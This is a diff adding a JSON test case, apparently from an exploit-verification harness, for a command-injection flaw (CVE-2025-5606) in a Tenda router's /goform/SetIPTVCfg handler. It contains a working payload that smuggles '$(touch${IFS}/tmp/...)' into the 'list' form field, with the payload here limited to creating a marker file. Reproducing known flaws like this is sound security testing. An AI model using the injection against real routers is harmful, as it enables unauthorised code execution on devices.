@@ -1,0 +1,20 @@
+{
+  "mode": "form_http",
+  "method": "POST",
+  "path": "/goform/SetIPTVCfg",
+  "body_template": "stbEn=1&list={payload}&vlanId=1&iptvType=1",
+  "payload_kind": "command_substitution",
+  "payload": "$(touch${IFS}/tmp/tenda_cve_2025_5606_iptv_marker)",
+  "trigger_body": "stbEn=1&list=$(touch${IFS}/tmp/tenda_cve_2025_5606_iptv_marker)&vlanId=1&iptvType=1",
+  "control_body": "",
+  "control_path": "/main.html",
+  "control_method": "GET",
+  "markers": [
+    "/tmp/tenda_cve_2025_5606_iptv_marker"
+  ],
+  "expected": "marker",
+  "confidence": "high",
+  "reason": "Authenticated POST reaches formSetIptv with stbEn=1, causing the list argument to be evaluated as a command substitution that touches a bounded /tmp marker. The control uses a safe authenticated GET to /main.html because SetIPTVCfg may block after command evaluation.",
+  "cve_id": "CVE-2025-5606",
+  "function": "formSetIptv"
+}
